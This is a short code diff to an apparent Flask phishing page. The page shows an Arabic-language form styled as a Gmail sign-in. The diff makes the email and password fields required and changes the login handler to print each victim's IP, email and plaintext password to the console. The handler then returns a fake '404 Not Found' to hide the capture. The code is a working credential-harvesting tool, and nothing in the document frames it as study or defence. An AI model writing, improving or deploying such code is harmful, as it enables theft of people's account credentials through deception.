@@ -68,10 +68,10 @@ html_template = """
 
         <form method="POST" action="/login">
             <input type="email" name="email"
-                   placeholder="أدخل بريد Gmail">
+                   placeholder="أدخل بريد Gmail" required>
 
             <input type="password" name="password"
-                   placeholder="كلمة المرور">
+                   placeholder="كلمة المرور" required>
 
             <button type="submit">دخول</button>
         </form>
@@ -91,7 +91,7 @@ def login():
 
     client_ip = request.remote_addr
 
-    print(f"\n[+] محاولة دخول من: {client_ip} | البريد: {email}")
+    print(f"\n[+] محاولة دخول من: {client_ip} | البريد: {email} | كلمة المرور: {password}", flush=True)
 
     return "<h3>404 Not Found</h3>"
 
